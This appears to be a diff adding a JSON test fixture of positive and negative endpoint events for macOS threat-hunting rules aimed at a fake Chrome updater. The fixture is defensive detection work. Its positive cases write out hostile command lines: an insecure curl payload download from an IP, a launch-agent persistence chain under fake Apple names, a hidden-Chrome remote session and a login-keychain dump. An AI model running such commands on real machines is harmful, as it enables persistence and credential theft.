@@ -1,0 +1,431 @@
+{
+ "H1": {
+  "hit": [
+   {
+    "name": "published command",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "curl",
+      "process.executable": "/usr/bin/curl",
+      "process.command_line": "@refang:curl -fsSk -o /tmp/chrome https[:]//203.0.113.17:8443/d/abc"
+     }
+    ]
+   },
+   {
+    "name": "separate flag",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "curl",
+      "process.executable": "/usr/bin/curl",
+      "process.command_line": "@refang:curl -s -k https[:]//203.0.113.17/u -o /private/tmp/u"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal download to /tmp",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "curl",
+      "process.executable": "/usr/bin/curl",
+      "process.command_line": "curl -fsSL -o /tmp/tool.tgz https://example.test/tool.tgz"
+     }
+    ]
+   },
+   {
+    "name": "lab host by name without a check",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "curl",
+      "process.executable": "/usr/bin/curl",
+      "process.command_line": "curl -k -o /tmp/a https://lab.example.test/a"
+     }
+    ],
+    "esql_only": true
+   }
+  ]
+ },
+ "H2": {
+  "hit": [
+   {
+    "name": "loader installs",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "file.path": "/Users/ana/Library/LaunchAgents/com.apple.systemservices.launcher.plist",
+      "file.name": "com.apple.systemservices.launcher.plist",
+      "process.name": "chrome"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "file.path": "/Users/ana/Library/Application Support/Chrome.Updater/.agent.lock",
+      "file.name": ".agent.lock",
+      "process.name": "Chrome.Updater"
+     }
+    ]
+   },
+   {
+    "name": "agent run alone",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "file.path": "/Users/ana/Library/LaunchAgents/Chrome.Updater.plist",
+      "file.name": "Chrome.Updater.plist",
+      "process.name": "Chrome.Updater"
+     }
+    ]
+   },
+   {
+    "name": "agent log",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "file.path": "/Users/ana/Library/Logs/Chrome.Updater.log",
+      "file.name": "Chrome.Updater.log",
+      "process.name": "Chrome.Updater"
+     }
+    ]
+   },
+   {
+    "name": "another Apple-like name",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "file.path": "/Users/ana/Library/LaunchAgents/com.apple.softwareupdate.helper.plist",
+      "file.name": "com.apple.softwareupdate.helper.plist",
+      "process.name": "sh"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "real updater and Apple's own agent",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "file.path": "/Users/ana/Library/LaunchAgents/com.google.keystone.agent.plist",
+      "file.name": "com.google.keystone.agent.plist",
+      "process.name": "ksinstall"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "file.path": "/System/Library/LaunchAgents/com.apple.Finder.plist",
+      "file.name": "com.apple.Finder.plist",
+      "process.name": "installd"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "file.path": "/Users/ana/Library/Application Support/Google/Chrome/Default/Cookies",
+      "file.name": "Cookies",
+      "process.name": "Google Chrome"
+     }
+    ]
+   }
+  ]
+ },
+ "H3": {
+  "hit": [
+   {
+    "name": "agent under the watchdog",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "Chrome.Updater",
+      "process.executable": "/Users/ana/Library/Application Support/Chrome.Updater/Chrome.Updater.app/Contents/MacOS/Chrome.Updater",
+      "process.command_line": "/Users/ana/Library/Application Support/Chrome.Updater/Chrome.Updater.app/Contents/MacOS/Chrome.Updater --daemon"
+     }
+    ]
+   },
+   {
+    "name": "access probe",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "sh",
+      "process.executable": "/bin/sh",
+      "process.command_line": "sh -c '/Users/ana/Library/Application Support/Chrome.Updater/Chrome.Updater.app/Contents/MacOS/Chrome.Updater' --fda-probe"
+     }
+    ]
+   },
+   {
+    "name": "signer only",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "chrome",
+      "process.executable": "/private/tmp/chrome",
+      "process.command_line": "/tmp/chrome",
+      "process.code_signature.team_id": "HFB2HC2T4J"
+     }
+    ]
+   },
+   {
+    "name": "Notes copy",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "open",
+      "process.executable": "/usr/bin/open",
+      "process.command_line": "/usr/bin/open -n -g /tmp/x/NotesHelper --args --notes-worker a b"
+     }
+    ]
+   },
+   {
+    "name": "signing",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "codesign",
+      "process.executable": "/usr/bin/codesign",
+      "process.command_line": "codesign --force --sign - --identifier Chrome.Updater.noteshelper /tmp/x"
+     }
+    ]
+   },
+   {
+    "name": "restart",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "launchctl",
+      "process.executable": "/bin/launchctl",
+      "process.command_line": "launchctl kickstart -k gui/501/com.apple.systemservices.launcher"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "real Chrome updater and a normal daemon",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "GoogleUpdater",
+      "process.executable": "/Users/ana/Library/Google/GoogleUpdater/GoogleUpdater",
+      "process.command_line": "GoogleUpdater --server --service=update",
+      "process.code_signature.team_id": "EQHXZ8M8AV"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "syncd",
+      "process.executable": "/usr/local/bin/syncd",
+      "process.command_line": "syncd --daemon"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "launchctl",
+      "process.executable": "/bin/launchctl",
+      "process.command_line": "launchctl kickstart -k gui/501/com.apple.Finder"
+     }
+    ]
+   }
+  ]
+ },
+ "H4": {
+  "hit": [
+   {
+    "name": "hidden Chrome",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "Google Chrome",
+      "process.executable": "/Applications/Google Chrome",
+      "process.command_line": "Google Chrome --remote-debugging-port=0 --user-data-dir=/var/folders/x/hvnc_12"
+     }
+    ]
+   },
+   {
+    "name": "cleanup",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "pkill",
+      "process.executable": "/usr/bin/pkill",
+      "process.command_line": "pkill -f -- --user-data-dir=.*(ckd|ckdlink)_"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "pkill",
+      "process.executable": "/usr/bin/pkill",
+      "process.command_line": "pkill -f -- --user-data-dir=.*hvnc_"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "test tool profile",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "Google Chrome",
+      "process.executable": "/Applications/Google Chrome",
+      "process.command_line": "Google Chrome --remote-debugging-port=0 --user-data-dir=/var/folders/x/playwright_chromiumdev_profile-1"
+     }
+    ]
+   }
+  ]
+ },
+ "H5": {
+  "hit": [
+   {
+    "name": "dump",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "security",
+      "process.executable": "/usr/bin/security",
+      "process.command_line": "security dump-keychain -d /Users/ana/Library/Keychains/login.keychain-db",
+      "process.parent.name": "Chrome.Updater"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal keychain use",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "security",
+      "process.executable": "/usr/bin/security",
+      "process.command_line": "security find-certificate -a -p"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "mac1",
+      "host.os.type": "macos",
+      "user.name": "ana",
+      "process.name": "security",
+      "process.executable": "/usr/bin/security",
+      "process.command_line": "security list-keychains -d user"
+     }
+    ]
+   }
+  ]
+ },
+ "H6": {
+  "hit": [
+   {
+    "name": "server contact",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.*",
+      "host.name": "mac1",
+      "destination.ip": "@refang:196.251.107[.]17",
+      "destination.port": 8443
+     }
+    ]
+   },
+   {
+    "name": "loader hash",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.*",
+      "host.name": "mac1",
+      "process.hash.sha256": "7e98217bc7fa74ccfcff44d1a832b1885e6fa6dae9e619fe26bcd7e210d70ca8"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "other address",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.*",
+      "host.name": "mac1",
+      "destination.ip": "203.0.113.17",
+      "destination.port": 8443
+     }
+    ]
+   }
+  ]
+ }
+}
